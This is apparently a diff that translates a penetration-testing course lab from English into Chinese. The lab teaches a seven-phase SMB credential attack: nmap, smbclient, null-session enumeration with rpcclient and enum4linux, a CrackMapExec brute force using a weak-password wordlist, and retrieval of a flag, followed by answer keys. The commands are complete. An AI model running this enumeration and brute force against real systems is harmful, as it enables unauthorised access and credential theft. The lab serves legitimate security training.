@@ -1,34 +1,34 @@
-# Exercise 3.5: Full Credential Attack
+# 练习 3.5：完整凭据攻击
 
-## Before You Begin
+## 开始之前
 
-Exercise 3.5 is the capstone lab for Chapters 2 and 3. Everything you have learned; port scanning, share listing, null session enumeration, manual credential testing, scripted loops, and CrackMapExec; comes together in a single end-to-end attack chain. The full chain shows how a real penetration test unfolds: methodical, multi-phase, and building on each discovery.
+练习 3.5 是第 2 章和第 3 章的收官实验。你学到的一切；端口扫描、共享列出、空会话枚举、手动凭据测试、脚本化循环以及 CrackMapExec；都汇聚到一条端到端的攻击链中。这条完整链条展示了真实渗透测试如何展开：有条不紊、多阶段，并且每一步都建立在上一项发现之上。
 
-## Scenario
+## 场景
 
-James Mitchell wants to see the full attack chain demonstrated end-to-end. Starting from nothing but a target IP address, you will move through initial service detection, share enumeration, credential discovery, and authenticated access. The goal is to prove that you can chain every technique from the previous labs into one continuous workflow.
+James Mitchell 想看到完整攻击链端到端的演示。你将从仅仅一个目标 IP 地址开始，依次经历初始服务探测、共享枚举、凭据发现和已认证访问。目标是证明你能把之前各个实验中的每项技术串联成一个连续的工作流。
 
-## Your Objectives
+## 你的目标
 
-- Execute the complete SMB credential attack chain from service discovery through data retrieval
-- Combine all techniques from Chapters 2 and 3 into a single workflow
-- Discover multiple valid credential pairs
-- Capture the flag
+- 执行从服务发现到数据获取的完整 SMB 凭据攻击链
+- 把第 2 章和第 3 章的所有技术组合进一个单一工作流
+- 发现多组有效凭据
+- 获取 Flag
 
 ---
 
-## Background: The Complete SMB Attack Chain
+## 背景：完整的 SMB 攻击链
 
-A professional SMB assessment follows a seven-phase workflow. Each phase feeds into the next; service discovery tells you SMB is running; share enumeration reveals targets; null sessions provide usernames; credentials unlock the data.
+专业的 SMB 评估遵循一个七阶段工作流。每个阶段都为下一阶段提供输入；服务发现告诉你 SMB 正在运行；共享枚举揭示目标；空会话提供用户名；凭据解锁数据。
 
 ```mermaid
 graph LR
-    A["Phase 1<br/>Service Discovery"] --> B["Phase 2<br/>Share Enumeration"]
-    B --> C["Phase 3<br/>Anonymous Access Testing"]
-    C --> D["Phase 4<br/>Null Session Enumeration"]
-    D --> E["Phase 5<br/>Username Extraction"]
-    E --> F["Phase 6<br/>Credential Attack"]
-    F --> G["Phase 7<br/>Authenticated Access"]
+    A["第 1 阶段<br/>服务发现"] --> B["第 2 阶段<br/>共享枚举"]
+    B --> C["第 3 阶段<br/>匿名访问测试"]
+    C --> D["第 4 阶段<br/>空会话枚举"]
+    D --> E["第 5 阶段<br/>用户名提取"]
+    E --> F["第 6 阶段<br/>凭据攻击"]
+    F --> G["第 7 阶段<br/>已认证访问"]
 
     style A fill=#2a6496,color:#fff
     style B fill=#2a6496,color:#fff
@@ -39,104 +39,104 @@ graph LR
     style G fill=#6aaa64,color:#fff
 ```
 
-1. **Service Discovery**: Use Nmap to confirm SMB is running on the target
-2. **Share Enumeration**: Use smbclient to list available shares
-3. **Anonymous Access Testing**: Attempt to connect without credentials
-4. **Null Session Enumeration**: Extract information using rpcclient or enum4linux
-5. **Username Extraction**: Parse enumeration output into a clean wordlist
-6. **Credential Attack**: Use CrackMapExec to test username/password combinations
-7. **Authenticated Access**: Connect with valid credentials and retrieve data
+1. **服务发现**：使用 Nmap 确认目标上正在运行 SMB
+2. **共享枚举**：使用 smbclient 列出可用的共享
+3. **匿名访问测试**：尝试在没有凭据的情况下连接
+4. **空会话枚举**：使用 rpcclient 或 enum4linux 提取信息
+5. **用户名提取**：把枚举输出解析成一份干净的字典
+6. **凭据攻击**：使用 CrackMapExec 测试用户名/口令组合
+7. **已认证访问**：使用有效凭据连接并获取数据
 
-The seven-phase workflow mirrors the methodology described in PTES, OWASP, and NIST penetration testing frameworks. Each phase builds on the output of the one before it.
+这个七阶段工作流映射了 PTES、OWASP 和 NIST 渗透测试框架中描述的方法论。每个阶段都建立在前一阶段的输出之上。
 
-## Tool Primer: Orchestration Workflow
+## 工具入门：编排工作流
 
-There are no new tools in this exercise. You are orchestrating everything you have already learned into a single pipeline:
+本次练习没有新工具。你正在把已经学到的一切编排进一个单一的流水线：
 
 ```
 nmap → smbclient -L → smbclient -N → rpcclient/enum4linux → grep/cut → crackmapexec → smbclient -U
 ```
 
-The skill here is not any individual command; it is knowing which tool to use at each phase and how to pass results from one phase to the next.
+这里的技能不在于任何单条命令；而在于知道在每个阶段该用哪个工具，以及如何把结果从一个阶段传递到下一个阶段。
 
 ---
 
-## Walkthrough
+## 操作步骤
 
-### Phase 1: Service Discovery
+### 阶段 1：服务发现
 
-Start with a version-detection scan on port 445 to confirm SMB is running and identify the protocol version.
+先对 445 端口做一次版本探测扫描，确认 SMB 正在运行并识别协议版本。
 
-!!! kali "Confirm SMB with a version scan"
-    The `-sV` flag probes the service banner so you can identify the SMB protocol version. Replace `<target_ip>` with the IP shown in the Active Lab View.
+!!! kali "用版本扫描确认 SMB"
+    `-sV` 标志会探测服务横幅，以便你识别 SMB 协议版本。把 `<target_ip>` 替换为活动实验视图中显示的 IP。
 
     ```bash
     nmap -sV -p 445 <target_ip>
     ```
 
-    You should see port 445 open with an SMB-related service. Note the version information; this target supports SMBv2/v3 only.
+    你应当会看到 445 端口开放，并运行着与 SMB 相关的服务。记下版本信息；该目标仅支持 SMBv2/v3。
 
-### Phase 2: Share Discovery
+### 阶段 2：共享发现
 
-List the available shares using a null session.
+使用空会话列出可用的共享。
 
-!!! kali "List shares with a null session"
-    The `-L` flag lists shares and `-N` skips the password prompt for the anonymous null session.
+!!! kali "用空会话列出共享"
+    `-L` 标志列出共享，`-N` 跳过匿名空会话的口令提示。
 
     ```bash
     smbclient -L //<target_ip> -N
     ```
 
-    Review the output. You should see a share named **flag** in the listing. The **flag** share is your target. Note any other shares that appear as well.
+    查看输出。你应当会在列表中看到一个名为 **flag** 的共享。**flag** 共享就是你的目标。同时记下出现的其他任何共享。
 
-### Phase 3: Anonymous Access Test
+### 阶段 3：匿名访问测试
 
-Try to connect to the flag share without credentials.
+尝试在没有凭据的情况下连接到 flag 共享。
 
-!!! kali "Test anonymous access to the flag share"
-    The `-N` flag attempts the connection with no password to see whether the share permits anonymous access.
+!!! kali "测试对 flag 共享的匿名访问"
+    `-N` 标志会尝试在没有口令的情况下建立连接，以查看该共享是否允许匿名访问。
 
     ```bash
     smbclient //<target_ip>/flag -N
     ```
 
-    You should receive an `NT_STATUS_ACCESS_DENIED` error. The share exists, but it requires authentication. Anonymous access is not permitted; you need valid credentials to proceed.
+    你应当会收到 `NT_STATUS_ACCESS_DENIED` 错误。该共享存在，但需要认证。不允许匿名访问；你需要有效凭据才能继续。
 
-### Phase 4: Null Session Enumeration
+### 阶段 4：空会话枚举
 
-Although the share is locked down, null session enumeration may still reveal useful information.
+尽管该共享已被锁定，空会话枚举仍可能揭示有用的信息。
 
-!!! kali "Run a full null session enumeration"
-    The `-a` flag runs every enum4linux check (users, groups, shares, and policy) against the target.
+!!! kali "运行完整的空会话枚举"
+    `-a` 标志会针对目标运行 enum4linux 的每一项检查（用户、组、共享和策略）。
 
     ```bash
     enum4linux -a <target_ip>
     ```
 
-Or perform the same enumeration manually with rpcclient.
+或者用 rpcclient 手动执行同样的枚举。
 
-!!! kali "Enumerate users manually with rpcclient"
-    The null session queries the domain user list directly when you want a faster, targeted result than enum4linux.
+!!! kali "用 rpcclient 手动枚举用户"
+    当你想要比 enum4linux 更快、更有针对性的结果时，空会话会直接查询域用户列表。
 
     ```bash
     rpcclient -U "" -N <target_ip> -c 'enumdomusers'
     ```
 
-    Look through the output carefully. You should find three usernames: **admin**, **user1**, and **test**. These are the accounts configured on the target.
+    仔细浏览输出。你应当会找到三个用户名：**admin**、**user1** 和 **test**。这些是目标上配置的账户。
 
-### Phase 5: Username Extraction
+### 阶段 5：用户名提取
 
-Extract the usernames into a clean wordlist file. The wordlist is the bridge between enumeration and attack.
+把用户名提取到一个干净的字典文件中。字典是枚举与攻击之间的桥梁。
 
-!!! kali "Extract usernames into users.txt"
-    The pipeline runs the enumeration command, filters out everything but the usernames, writes them to a file, and prints the result.
+!!! kali "把用户名提取到 users.txt"
+    这个管道运行枚举命令，滤除除用户名之外的一切，把它们写入文件，并打印结果。
 
     ```bash
     rpcclient -U "" -N <target_ip> -c 'enumdomusers' | grep -oP 'user:\[\K[^\]]+' > users.txt
     cat users.txt
     ```
 
-    Verify that users.txt contains exactly three entries:
+    确认 users.txt 恰好包含三个条目：
 
     ```
     admin
@@ -144,12 +144,12 @@ Extract the usernames into a clean wordlist file. The wordlist is the bridge bet
     test
     ```
 
-### Phase 6: Credential Attack
+### 阶段 6：凭据攻击
 
-Create a password wordlist containing common weak passwords.
+创建一份包含常见弱口令的口令字典。
 
-!!! kali "Create the password wordlist"
-    The heredoc writes seven common weak passwords to `passwords.txt`, one per line.
+!!! kali "创建口令字典"
+    heredoc 会把七个常见弱口令写入 `passwords.txt`，每行一个。
 
     ```bash
     cat > passwords.txt << 'EOF'
@@ -163,38 +163,38 @@ Create a password wordlist containing common weak passwords.
     EOF
     ```
 
-Now run CrackMapExec against the target using both wordlists.
+现在使用两个字典对目标运行 CrackMapExec。
 
-!!! kali "Brute force all users with continue-on-success"
-    The `--continue-on-success` flag keeps testing after the first valid pair so every weak account is discovered, not just the first.
+!!! kali "使用 continue-on-success 对所有用户进行暴力破解"
+    `--continue-on-success` 标志会在找到第一组有效凭据后继续测试，从而发现每一个弱账户，而不只是第一个。
 
     ```bash
     crackmapexec smb <target_ip> -u users.txt -p passwords.txt --continue-on-success
     ```
 
-    Look for lines marked with `[+]` in the output. You should see three successful authentications:
+    在输出中寻找标记为 `[+]` 的行。你应当会看到三次成功认证：
 
 - **admin:admin**
 - **user1:password**
 - **test:test123**
 
-Three different users, three different weak passwords, all discovered in a single automated pass.
+三个不同的用户，三个不同的弱口令，全都在一次自动化遍历中被发现。
 
-### Phase 7: Authenticated Access
+### 阶段 7：已认证访问
 
-Connect to the flag share using any of the valid credential pairs.
+使用任意一组有效凭据连接到 flag 共享。
 
-!!! kali "Authenticate to the flag share"
-    The `-U admin%admin` syntax supplies a discovered username and password inline.
+!!! kali "认证到 flag 共享"
+    `-U admin%admin` 语法以内联方式提供发现的用户名和口令。
 
     ```bash
     smbclient //<target_ip>/flag -U admin%admin
     ```
 
-Once connected, list the contents, download the flag, and disconnect.
+连接后，列出内容、下载 Flag 并断开连接。
 
-!!! kali "Download the flag from the SMB session"
-    Run these at the `smb: \>` prompt. The `ls` lists the share, `get` copies `flag.txt` to your Kali directory, and `exit` closes the session.
+!!! kali "从 SMB 会话下载 Flag"
+    在 `smb: \>` 提示符下运行这些命令。`ls` 列出共享，`get` 把 `flag.txt` 复制到你的 Kali 目录，`exit` 关闭会话。
 
     ```bash
     smb: \> ls
@@ -202,66 +202,66 @@ Once connected, list the contents, download the flag, and disconnect.
     smb: \> exit
     ```
 
-Read the flag file.
+读取 Flag 文件。
 
-!!! kali "Read the downloaded flag"
-    The downloaded `flag.txt` now sits in your Kali working directory.
+!!! kali "读取下载的 Flag"
+    下载的 `flag.txt` 现在位于你的 Kali 工作目录中。
 
     ```bash
     cat flag.txt
     ```
 
-    The flag is in `OCR{<flag_here>}` format.
+    Flag 的格式为 `OCR{<flag_here>}`。
 
 ---
 
-### Record Your Findings
+### 记录你的发现
 
-> **Phase 1; Nmap output:**
+> **阶段 1；Nmap 输出：**
 >
 > ```
 > (paste your Nmap output here)
 > ```
 >
-> **Phase 2; Share listing:**
+> **阶段 2；共享列表：**
 >
 > ```
 > (paste your smbclient -L output here)
 > ```
 >
-> **Phase 3; Anonymous access test:**
+> **阶段 3；匿名访问测试：**
 >
 > ```
 > (paste the access denied output here)
 > ```
 >
-> **Phase 4; Enumeration output:**
+> **阶段 4；枚举输出：**
 >
 > ```
 > (paste your enum4linux or rpcclient output here)
 > ```
 >
-> **Phase 5; Extracted usernames:**
+> **阶段 5；提取出的用户名：**
 >
 > ```
 > (paste the contents of users.txt here)
 > ```
 >
-> **Phase 6; CrackMapExec output:**
+> **阶段 6；CrackMapExec 输出：**
 >
 > ```
 > (paste your CrackMapExec output here)
 > ```
 >
-> **Valid credentials discovered:**
+> **发现的有效凭据：**
 >
-> | Username | Password |
+> | 用户名 | 口令 |
 > |----------|----------|
 > |          |          |
 > |          |          |
 > |          |          |
 >
-> **Phase 7; Flag:**
+> **阶段 7；Flag：**
 >
 > ```
 > (paste your flag here)
@@ -269,41 +269,41 @@ Read the flag file.
 
 ---
 
-## Analysis Questions
+## 分析问题
 
-Take a moment to think through these questions. They reinforce the methodology behind the attack chain.
+花点时间思考这些问题。它们会强化攻击链背后的方法论。
 
-**1. Three users had three different passwords (admin/admin, user1/password, test/test123). None of them are the same. What does this tell you about the organization's password practices?**
+**1. 三个用户有三个不同的口令（admin/admin、user1/password、test/test123）。它们没有一个相同。这说明该组织的口令实践怎样？**
 
-??? note "Reveal Answer"
+??? note "显示答案"
 
-    There is no enforced password policy or standard. Each user chose their own weak password independently. No minimum complexity requirement exists. In a real environment, this suggests decentralized account management where individual users are left to pick their own credentials without any organizational controls.
+    没有强制的口令策略或标准。每个用户都独立选择了自己的弱口令。不存在最低复杂性要求。在真实环境中，这表明账户管理是分散的，个人用户被放任自行选择凭据，没有任何组织层面的管控。
 
-**2. You discovered all three credential pairs. What would you do next in a real penetration test?**
+**2. 你发现了全部三组凭据。在一次真实的渗透测试中，你接下来会做什么？**
 
-??? note "Reveal Answer"
+??? note "显示答案"
 
-    Test each pair against other services running on the network; RDP, WinRM, MSSQL, and any other authenticated service. Credential reuse is extremely common, and Chapter 8 covers this technique in depth. You would also enumerate what each account can access, since different users may have different share permissions and privilege levels. Finally, check for privilege escalation opportunities using the access you have gained.
+    把每一组凭据拿到网络上运行的其他服务上测试；RDP、WinRM、MSSQL，以及任何其他需要认证的服务。凭据复用极其常见，第 8 章会深入介绍这项技术。你还会枚举每个账户能访问什么，因为不同用户可能拥有不同的共享权限和权限级别。最后，利用你已经获得的访问权限检查权限提升的机会。
 
-**3. If you had skipped Phase 4 (enumeration) and only tested "admin," you would have found admin:admin. Why is it important to test all three users?**
+**3. 如果你跳过阶段 4（枚举）、只测试 “admin”，你会找到 admin:admin。为什么测试全部三个用户很重要？**
 
-??? note "Reveal Answer"
+??? note "显示答案"
 
-    Different users may have access to different shares and different privilege levels. In a real engagement, a service account (like svc_backup) might have more access than a regular admin account. Full credential discovery provides the most thorough assessment. Stopping at the first valid pair leaves potential access paths undiscovered.
+    不同用户可能可以访问不同的共享，并拥有不同的权限级别。在真实项目中，服务账户（比如 svc_backup）可能比普通 admin 账户拥有更多访问权限。完整的凭据发现能提供最彻底的评估。止步于第一组有效凭据会让潜在的访问路径未被发现。
 
-**4. Map each phase of this exercise to the corresponding chapter or lab where you first learned the technique.**
+**4. 把本次练习的每个阶段映射到你第一次学到该技术时所对应的章或实验。**
 
-??? note "Reveal Answer"
+??? note "显示答案"
 
-    Phase 1 (Service Discovery): Exercise 1.3; version detection. Phase 2 (Share Discovery): Exercise 2.2; share listing. Phase 3 (Anonymous Access): Exercise 2.3; anonymous access. Phase 4 (Null Session Enumeration): Exercises 2.7-2.8; user enumeration. Phase 5 (Username Extraction): Exercise 3.4; extraction techniques. Phase 6 (Credential Attack): Exercise 3.3; CrackMapExec. Phase 7 (Authenticated Access): Exercise 3.1; authenticated access. Every skill in this capstone builds on something you have already practiced.
+    阶段 1（服务发现）：练习 1.3；版本探测。阶段 2（共享发现）：练习 2.2；共享列出。阶段 3（匿名访问）：练习 2.3；匿名访问。阶段 4（空会话枚举）：练习 2.7-2.8；用户枚举。阶段 5（用户名提取）：练习 3.4；提取技术。阶段 6（凭据攻击）：练习 3.3；CrackMapExec。阶段 7（已认证访问）：练习 3.1；已认证访问。这个收官实验中的每项技能都建立在你已经练习过的内容之上。
 
 ---
 
-## Key Takeaways
+## 关键要点
 
-- The complete SMB attack chain has seven phases, each building on the previous one
-- Multiple valid credentials are common; always use `--continue-on-success` to find them all
-- this exercise combined techniques from Exercises 1.3, 2.2, 2.3, 2.7, 3.3, and 3.4 into one workflow
-- In real engagements, discovered credentials should be tested against every service on the network (Chapter 8 covers this)
-- The methodology (discover, enumerate, attack, access) applies to every protocol, not just SMB
-- You have mastered SMB from reconnaissance through exploitation. The next chapter applies similar techniques to a completely different protocol; Remote Desktop Protocol (RDP).
+- 完整的 SMB 攻击链有七个阶段，每个阶段都建立在上一阶段之上
+- 多组有效凭据很常见；始终使用 `--continue-on-success` 把它们全部找出
+- 本次练习把练习 1.3、2.2、2.3、2.7、3.3 和 3.4 中的技术组合进一个工作流
+- 在真实项目中，发现的凭据应当拿到网络上的每个服务上测试（第 8 章会介绍）
+- 这套方法论（发现、枚举、攻击、访问）适用于每种协议，而不只是 SMB
+- 你已经掌握了从侦察到利用的 SMB 全部内容。下一章会把类似的技术应用到一个完全不同的协议；远程桌面协议（RDP）。
